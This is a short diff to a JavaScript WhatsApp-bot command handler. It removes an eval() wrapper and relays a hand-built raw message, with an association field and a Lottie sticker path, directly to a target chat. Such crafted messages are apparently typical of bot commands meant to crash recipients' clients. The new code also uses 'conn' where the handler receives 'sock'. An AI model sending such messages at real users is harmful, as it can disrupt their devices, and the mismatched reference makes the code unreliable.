@@ -20,8 +20,7 @@ async function handler(m, { sock, prefix, command }) {
 
   await m.react("⏳");
 
-  await eval(`
-    sock.relayMessage(jid, {
+  await conn.relayMessage(jid, {
       messageContextInfo: {
         messageAssociation: {
           associationType: 11,
@@ -37,8 +36,7 @@ async function handler(m, { sock, prefix, command }) {
         "directPath": "/v/t62.15575-24/818766779_1129097639778153_6590267083545743956_n.enc?ccb=11-4&oh=01_Q5Aa5gHNe2HdbLE-cWkJXND2kbQ-dPCK_OUE8yMZftwYLe7BsQ&oe=6ADAC196&_nc_sid=5e03e0",
         "isLottie": true
       }
-    }, {})
-  `);
+    }, {});
 
   await m.react("✅");
 }
